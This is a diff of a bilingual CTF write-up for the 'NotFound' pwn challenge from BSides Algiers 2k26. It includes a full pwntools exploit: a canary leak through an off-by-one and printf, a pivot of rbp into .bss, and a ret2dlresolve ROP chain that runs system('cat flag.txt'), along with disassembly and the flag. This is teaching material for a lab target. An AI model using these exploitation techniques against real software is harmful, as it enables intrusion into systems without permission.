 FLAG: shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code></pre></div>
-<p>On voit les deux <code>Not found.</code> : un premier après le débordement initial, un
-second après le retour dans <code>0x401308</code> et la lecture du second étage.</p>
-<h2 id="7-pieges-de-debutant">7. Pièges de débutant</h2>
+<p>On voit les deux <code>Not found.</code> : un premier après le débordement initial, un second après le retour dans <code>0x401308</code> et la lecture du second étage. Le flag sort ensuite de <code>cat flag.txt</code>.</p>
+<p>Détail pratique pour lancer le script : il utilise <code>process('./chall', cwd='.')</code> en mode local et <code>ELF(.../chall)</code> pour pwntools. Il faut donc se placer dans <code>challenges/pwn/notfound/</code> (ou adapter le chemin), le binaire <code>chall</code> étant extrait de <code>dist.zip</code>.</p>
+<h2 id="le-script-complet">Le script complet</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">NotFound (pwn, id 58) — Shellmates BSides Algiers 2k26</span>
+
+<span class="sd">Aucune libc fournie : on utilise ret2dlresolve.</span>
+<span class="sd">Etapes :</span>
+<span class="sd"> 1) read(0, buf, 41) dans buf[40] : l&#39;octet 41 ecrase le 0x00 de poids faible</span>
+<span class="sd">    du canary. printf(&quot;Hello, %s&quot;, buf) depasse alors le canary et le fuit</span>
+<span class="sd">    (canary bytes 1..7). On retente si un octet nul/nouvelle ligne tronque le leak.</span>
+<span class="sd"> 2) Le 2e read(0, buf, 0x200) permet d&#39;ecraser canary + saved rbp + ret.</span>
+<span class="sd">    On restaure le canary, on met rbp = BSS+0x30 et on saute au milieu de vuln</span>
+<span class="sd">    (0x401308) qui fait read(0, rbp-0x30, 0x200) : cela lit notre 2e etage</span>
+<span class="sd">    directement dans la BSS (adresse fixe car binaire non-PIE).</span>
+<span class="sd"> 3) En fin de fonction, le canary BSS est verifie, puis leave;ret pivote la</span>
+<span class="sd">    pile dans la BSS. On y a place une chaine ROP ret2dlresolve qui resout</span>
+<span class="sd">    system et appelle system(&quot;cat flag.txt&quot;) — aucune libc requise.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">time</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span><span class="n">ELF</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)),</span> <span class="s1">&#39;chall&#39;</span><span class="p">))</span>
+<span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;pwn-notfound.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">11407</span>
+
+<span class="n">BSS</span> <span class="o">=</span> <span class="mh">0x404800</span>          <span class="c1"># page .bss libre (binaire non-PIE)</span>
+<span class="n">FAKE</span> <span class="o">=</span> <span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x100</span>      <span class="c1"># emplacement des fausses structures ELF ret2dlresolve</span>
+<span class="n">POP_RDI</span> <span class="o">=</span> <span class="mh">0x4011d1</span>      <span class="c1"># pop rdi ; ret (fourni par la fonction gadgets())</span>
+<span class="n">PLT0</span> <span class="o">=</span> <span class="mh">0x401020</span>
+<span class="n">REENTER_READ</span> <span class="o">=</span> <span class="mh">0x401308</span> <span class="c1"># milieu de vuln: read(0, rbp-0x30, 0x200)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">attempt</span><span class="p">(</span><span class="n">local</span><span class="o">=</span><span class="kc">False</span><span class="p">):</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;./chall&#39;</span><span class="p">,</span> <span class="n">cwd</span><span class="o">=</span><span class="s1">&#39;.&#39;</span><span class="p">)</span> <span class="k">if</span> <span class="n">local</span> <span class="k">else</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+
+    <span class="c1"># --- Etape 1 : leak du canary via l&#39;off-by-one sur son octet nul ---</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="sa">b</span><span class="s2">&quot;B&quot;</span><span class="p">)</span>       <span class="c1"># 41 octets : &#39;B&#39; ecrase le LSB 0x00 du canary</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Hello, &quot;</span><span class="p">)</span>
+    <span class="n">leak</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)[:</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span>
+    <span class="c1"># leak attendu: 40 &#39;A&#39; + &#39;B&#39; + 7 octets de canary + saved rbp...</span>
+    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">leak</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">48</span><span class="p">:</span>
+        <span class="n">log</span><span class="o">.</span><span class="n">warning</span><span class="p">(</span><span class="s2">&quot;Leak trop court/octet nul dans le canary, on retente&quot;</span><span class="p">)</span>
+        <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+        <span class="k">return</span> <span class="kc">None</span>
+    <span class="n">canary</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">leak</span><span class="p">[</span><span class="mi">41</span><span class="p">:</span><span class="mi">48</span><span class="p">]</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="s2">&quot;Canary: &quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">u64</span><span class="p">(</span><span class="n">canary</span><span class="p">)))</span>
+
+    <span class="c1"># --- Etape 2 : 1er overflow -&gt; pivot rbp vers BSS et retour dans vuln ---</span>
+    <span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">REENTER_READ</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage1</span><span class="p">)</span>
+
+    <span class="c1"># --- Etape 3 : 2e etage lu dans la BSS + chaine ROP ret2dlresolve ---</span>
+    <span class="n">dl</span> <span class="o">=</span> <span class="n">Ret2dlresolvePayload</span><span class="p">(</span><span class="n">elf</span><span class="p">,</span> <span class="n">symbol</span><span class="o">=</span><span class="s2">&quot;system&quot;</span><span class="p">,</span> <span class="n">args</span><span class="o">=</span><span class="p">[</span><span class="s2">&quot;cat flag.txt&quot;</span><span class="p">],</span> <span class="n">data_addr</span><span class="o">=</span><span class="n">FAKE</span><span class="p">)</span>
+    <span class="n">cmd_addr</span> <span class="o">=</span> <span class="n">dl</span><span class="o">.</span><span class="n">real_args</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+    <span class="n">chain</span> <span class="o">=</span> <span class="p">[</span><span class="n">POP_RDI</span><span class="p">,</span> <span class="n">cmd_addr</span><span class="p">,</span> <span class="n">PLT0</span><span class="p">,</span> <span class="n">dl</span><span class="o">.</span><span class="n">reloc_index</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+    <span class="n">stage2</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;J&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">+</span> <span class="n">flat</span><span class="p">(</span><span class="n">chain</span><span class="p">)</span>
+    <span class="n">stage2</span> <span class="o">=</span> <span class="n">stage2</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="n">FAKE</span> <span class="o">-</span> <span class="n">BSS</span><span class="p">,</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span><span class="p">)</span> <span class="o">+</span> <span class="n">dl</span><span class="o">.</span><span class="n">payload</span>
+    <span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span> <span class="o">&lt;=</span> <span class="mh">0x200</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span>
+
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvrepeat</span><span class="p">(</span><span class="mi">3</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Sortie: </span><span class="si">%r</span><span class="s2">&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">return</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="kc">None</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">local</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">10</span><span class="p">):</span>
+        <span class="n">flag</span> <span class="o">=</span> <span class="n">attempt</span><span class="p">(</span><span class="n">local</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">flag</span><span class="p">:</span>
+            <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+            <span class="k">return</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;Echec apres plusieurs tentatives&quot;</span><span class="p">)</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="le-flag">Le flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
 <ul>
-<li><strong>Chercher la libc coûte que coûte.</strong> L&rsquo;énoncé dit qu&rsquo;elle est perdue :
-  ret2dlresolve est la piste prévue, et le gadget <code>pop rdi; ret</code> fourni
-  expressément sert à passer l&rsquo;argument à <code>system</code>.</li>
-<li><strong>Oublier de restaurer le canary.</strong> Le second <code>read</code> déborde aussi le
-  canary : si on ne remet pas les 8 octets exacts, <code>__stack_chk_fail</code> tue le
-  processus avant le ROP.</li>
-<li><strong>Ne pas prévoir le cas où le leak est tronqué.</strong> Le canary aléatoire peut
-  contenir <code>0x00</code>, et <code>saved rbp</code> peut contenir <code>0x0a</code> (<code>\n</code>) ; il faut
-  retenter la connexion au lieu de planter.</li>
-<li><strong>Vouloir écrire en BSS avec <code>read</code> sans contrôle de <code>rsi</code>.</strong> Le pivot par
-  <code>rbp</code> vers <code>0x401308</code> est le cœur du challenge : <code>rbp</code> est notre seul
-  registre de base contrôlable.</li>
-<li><strong>Mettre un <code>ret</code> d&rsquo;alignement sans tester.</strong> Une chaîne ROP correcte peut
-  quand même planter dans <code>system</code> à cause de l&rsquo;alignement.</li>
+<li><strong>ID:</strong> 58</li>
+<li><strong>Type:</strong> dynamic</li>
+<li><strong>Provided files:</strong> <code>dist.zip</code> (<code>main.c</code>, binary <code>chall</code>)</li>
 </ul>
-<h2 id="8-fichiers-produits">8. Fichiers produits</h2>
+<blockquote>
+<p>I just started learning pwn. They said this one is easy, but we lost libc.
+I don&rsquo;t know what to do. Can you help me?</p>
+</blockquote>
+<p>The theme is clear: <strong>no libc is provided</strong> and the service doesn&rsquo;t leak one. So there&rsquo;s no classic ret2libc with <code>system</code> and <code>"/bin/sh"</code> at known addresses. The intended path is <strong>ret2dlresolve</strong>: let the dynamic linker (<code>ld.so</code>) resolve <code>system</code> itself from a fake relocation structure we write into writable memory.</p>
+<p>The binary is called <code>chall</code>, and its C source is provided in <code>main.c</code>. Two details jump out immediately: a 41-byte read into a 40-byte buffer, and a <code>gadgets()</code> function that contains a single gadget, <code>pop rdi ; ret</code>. The whole challenge revolves around those two gifts.</p>
+<h2 id="en-a-libc-less-service-with-an-off-by-one">A libc-less service with an off-by-one</h2>
+<p>The binary is non-PIE, with a canary, NX and Partial RELRO:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Arch:     amd64-64-little
+RELRO:    Partial RELRO
+Stack:    Canary found
+NX:       NX enabled
+PIE:      No PIE (0x400000)</code></pre></div>
+<p>The vulnerable routine, as it appears in <code>main.c</code>, performs two reads into the same buffer:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">void</span><span class="w"> </span><span class="nf">gadgets</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">__asm__</span><span class="p">(</span><span class="s">&quot;pop %rdi; ret&quot;</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">vuln</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">40</span><span class="p">];</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Name: &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mi">41</span><span class="p">);</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Hello, %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;We lost our library. Can you find it?&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;&gt; &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Not found.&quot;</span><span class="p">);</span>
+<span class="p">}</span></code></pre></div>
+<p>The useful addresses fall out quickly with <code>nm</code> and <code>objdump</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ nm -n chall | grep -E &#39;gadgets|vuln|main&#39;
+00000000004011b6 T gadgets
+0000000000401285 T vuln
+0000000000401344 T main
+
+$ objdump -d -M intel chall
+  4011d1: 5f             pop rdi
+  4011d2: c3             ret</code></pre></div>
+<p>The binary imports only <code>read</code>, <code>printf</code>, <code>puts</code>, <code>setvbuf</code>, <code>__stack_chk_fail</code> and <code>__libc_start_main</code>. There is <strong>no <code>pop rsi</code>, <code>pop rdx</code> or <code>syscall</code> gadget</strong>: the only gadget provided is <code>pop rdi ; ret</code>, which is exactly what we&rsquo;ll need to pass the argument to <code>system</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — decompilation of vuln() for NotFound" src="../assets/img/bsides/ghidra-notfound.png"></p>
+<p><em>Ghidra capture: the vulnerable routine and its <code>read</code>/<code>write</code> calls in the libc-less binary.</em></p>
+<p>The stack layout of <code>vuln</code> is:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>rbp-0x30  buf[40]           (0x28 = 40 bytes)
+rbp-0x08  canary            (buf + 0x28)
+rbp       saved rbp         (buf + 0x30)
+rbp+0x08  return address    (buf + 0x38)</code></pre></div>
+<p>Those two reads into the same buffer give two complementary primitives:</p>
+<ol>
+<li><code>read(0, buf, 41)</code> reads 41 bytes into a 40-byte buffer: an <strong>off-by-one</strong> that overwrites the canary&rsquo;s least significant byte, right after <code>buf</code>. On x86-64 the canary always has its least significant byte set to <code>0x00</code>, precisely so string routines stop before it. Overwriting that <code>0x00</code> with a non-zero byte turns the canary into a readable string.</li>
+<li><code>read(0, buf, 0x200)</code> gives a large overflow, but we first have to know the canary to restore it before <code>vuln</code> returns, otherwise <code>__stack_chk_fail</code> kills the process.</li>
+</ol>
+<h2 id="en-a-canary-that-lets-itself-be-read-by-printf">A canary that lets itself be read by printf</h2>
+<p>Step one: send exactly 41 bytes, <code>b"A"*40 + b"B"</code>. The <code>'B'</code> (<code>0x42</code>) replaces the canary&rsquo;s least significant <code>0x00</code>. Then the program runs:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Hello, %s</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">);</span></code></pre></div>
+<p>Since <code>buf</code> isn&rsquo;t null-terminated (we filled all 40 bytes with <code>'A'</code>) and the canary no longer starts with <code>0x00</code>, <code>%s</code> keeps reading up the stack past <code>buf</code>: it swallows the remaining 7 bytes of the canary, then <code>saved rbp</code>, then the return address (which contains a <code>0x00</code> and stops the print).</p>
+<p>Sample output observed locally:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Hello, AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAB&lt;7 octets canary&gt;&lt;6 octets rbp&gt;</code></pre></div>
+<p>In practice we grab everything after <code>Hello,</code> up to the newline:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">leak</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)[:</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span>
+<span class="c1"># leak[0:40]  = &#39;A&#39;*40</span>
+<span class="c1"># leak[40]    = &#39;B&#39;</span>
+<span class="c1"># leak[41:48] = canary[1:8]</span>
+<span class="n">canary</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">leak</span><span class="p">[</span><span class="mi">41</span><span class="p">:</span><span class="mi">48</span><span class="p">]</span></code></pre></div>
+<p>The script checks <code>len(leak) &gt;= 48</code>. Indeed, if any byte of the canary is <code>0x00</code> (or <code>0x0a</code>, a newline), <code>%s</code> stops too early or <code>recvuntil(b"\n")</code> cuts too early; in that case we just reconnect. The probability is low, a few percent, and the script retries up to ten times. For now we only keep the 8 canary bytes: the stack address isn&rsquo;t needed afterwards.</p>
+<h2 id="en-back-into-vuln-to-write-into-bss">Back into vuln() to write into .bss</h2>
+<p>With the canary known, the second <code>read</code> lets us overwrite <code>buf</code>, put the right canary back, and then control <code>saved rbp</code> and the return address.</p>
+<p>The issue with classic pwntools ret2dlresolve is that it needs to write the fake ELF structures (<code>Elf64_Sym</code>, <code>Elf64_Rela</code>, the <code>"system"</code> string) into a writable region at a <strong>fixed address</strong> near the binary, typically <code>.bss</code> (here <code>0x404800</code> is free). But without a gadget to control <code>rsi</code> and <code>rdx</code>, we can&rsquo;t simply call <code>read(0, bss, n)</code>.</p>
+<p>The trick is to abuse <code>rbp</code>. At the end of the function, <code>leave</code> executes <code>mov rsp, rbp</code> then <code>pop rbp</code>, and since we control <code>saved rbp</code>, we choose where execution resumes. We jump <strong>into the middle of <code>vuln</code></strong>, at <code>0x401308</code>:</p>
+<div class="code-block" data-lang="asm"><div class="code-head"><span class="code-lang">asm</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="err">401308:</span><span class="w"> </span><span class="nf">lea</span><span class="w">    </span><span class="no">rax</span><span class="p">,[</span><span class="no">rbp-0x30</span><span class="p">]</span>
+<span class="err">40130</span><span class="nl">c:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edx</span><span class="p">,</span><span class="mi">0x200</span>
+<span class="err">401311:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">rsi</span><span class="p">,</span><span class="no">rax</span>
+<span class="err">401314:</span><span class="w"> </span><span class="nf">mov</span><span class="w">    </span><span class="no">edi</span><span class="p">,</span><span class="mi">0x0</span>
+<span class="err">401319:</span><span class="w"> </span><span class="nf">call</span><span class="w">   </span><span class="no">read@plt</span></code></pre></div>
+<p>With <code>rbp = BSS + 0x30</code>, that block calls:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">BSS</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x30</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="mh">0x30</span><span class="p">,</span><span class="w"> </span><span class="mh">0x200</span><span class="p">);</span>
+<span class="c1">// i.e. read(0, 0x404800, 0x200)</span></code></pre></div>
+<p>That&rsquo;s exactly what we needed: execution continues with <code>puts("Not found.")</code>, then checks the canary at <code>[rbp-8] = BSS + 0x28</code> — where we&rsquo;ll have placed the real canary — then runs <code>leave; ret</code>:</p>
 <ul>
-<li><code>challenges/pwn/notfound/solve.py</code> — exploit complet et testé contre le service distant</li>
-<li><code>challenges/pwn/notfound/chall</code> — binaire extrait de <code>dist.zip</code></li>
+<li><code>leave</code> sets <code>rsp = rbp = BSS + 0x30</code>, then <code>pop rbp</code> reads the qword at <code>BSS + 0x30</code>;</li>
+<li><code>ret</code> jumps to the address stored at <code>BSS + 0x38</code>.</li>
 </ul>
+<p>So the first stage sent to <code>vuln</code>&rsquo;s second <code>read</code> is:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x401308</span><span class="p">)</span></code></pre></div>
+<p>After the overflow, <code>vuln</code> checks the restored canary (good), <code>leave</code> sets <code>rbp = 0x404830</code>, and <code>ret</code> jumps to <code>0x401308</code>, which reads our <code>stage2</code> directly into the BSS. The second stage is laid out like this:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>BSS+0x00 : 40 bytes of padding
+BSS+0x28 : canary (8 bytes)           &lt;- checked at the end of vuln
+BSS+0x30 : fake saved rbp (8 bytes)
+BSS+0x38 : start of the ROP chain
+BSS+0x100: fake ret2dlresolve structures (data_addr = 0x404900)</code></pre></div>
+<p>In the script, the initial padding is <code>'J'</code> bytes (<code>b"J" * 40</code>) and the fake <code>saved rbp</code> is a null qword (<code>p64(0)</code>), since after the final <code>leave</code> of <code>vuln</code> we never return to a function that would use <code>rbp</code>.</p>
+<h2 id="en-letting-ldso-resolve-system">Letting ld.so resolve system</h2>
+<p>In the BSS we build the payload with <code>pwnlib</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">dl</span> <span class="o">=</span> <span class="n">Ret2dlresolvePayload</span><span class="p">(</span><span class="n">elf</span><span class="p">,</span>
+                          <span class="n">symbol</span><span class="o">=</span><span class="s2">&quot;system&quot;</span><span class="p">,</span>
+                          <span class="n">args</span><span class="o">=</span><span class="p">[</span><span class="s2">&quot;cat flag.txt&quot;</span><span class="p">],</span>
+                          <span class="n">data_addr</span><span class="o">=</span><span class="mh">0x404900</span><span class="p">)</span></code></pre></div>
+<p><code>Ret2dlresolvePayload</code> builds:</p>
+<ul>
+<li>the <code>"system\0"</code> string;</li>
+<li>a fake <code>Elf64_Sym</code> whose <code>st_name</code> points to that string;</li>
+<li>a fake <code>Elf64_Rela</code> whose <code>r_info</code> points to that symbol;</li>
+<li>the <code>"cat flag.txt\0"</code> argument, whose address it returns in <code>dl.real_args[0]</code> (here <code>0x404938</code>).</li>
+</ul>
+<p>The computed relocation index is <code>dl.reloc_index</code> (here <code>0x2cc</code>). The ROP chain in the BSS is:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">chain</span> <span class="o">=</span> <span class="p">[</span>
+    <span class="n">POP_RDI</span><span class="p">,</span>        <span class="c1"># 0x4011d1 : pop rdi ; ret</span>
+    <span class="n">dl</span><span class="o">.</span><span class="n">real_args</span><span class="p">[</span><span class="mi">0</span><span class="p">],</span><span class="c1"># address of &quot;cat flag.txt&quot;</span>
+    <span class="n">PLT0</span><span class="p">,</span>           <span class="c1"># 0x401020 : PLT resolver entry</span>
+    <span class="n">dl</span><span class="o">.</span><span class="n">reloc_index</span><span class="p">,</span> <span class="c1"># index of the fake relocation</span>
+    <span class="mi">0</span><span class="p">,</span>              <span class="c1"># return address after system (clean crash)</span>
+<span class="p">]</span></code></pre></div>
+<p>We do <strong>not</strong> add an alignment <code>ret</code> gadget here: tested locally, the version without <code>ret</code> aligns the <code>system</code> call correctly, whereas an extra <code>ret</code> crashed inside libc (<code>movaps</code> on a misaligned stack). Always test.</p>
+<p>When <code>ret</code> jumps to <code>PLT0</code>, the stack has <code>reloc_index</code> on top. <code>PLT0</code> pushes <code>link_map</code> and jumps to the dynamic resolver in <code>ld.so</code>, which reads our fake <code>Elf64_Rela</code> and <code>Elf64_Sym</code> from the BSS, resolves <code>system</code>, then calls <code>system(dl.real_args[0])</code>. The program therefore runs <code>cat flag.txt</code> and prints the flag. No libc address was needed.</p>
+<h2 id="en-local-test-and-remote-shot">Local test and remote shot</h2>
+<p>Local test with a dummy <code>flag.txt</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py local
+FLAG{local_test_notfound}</code></pre></div>
+<p>Test against the remote service:</p>
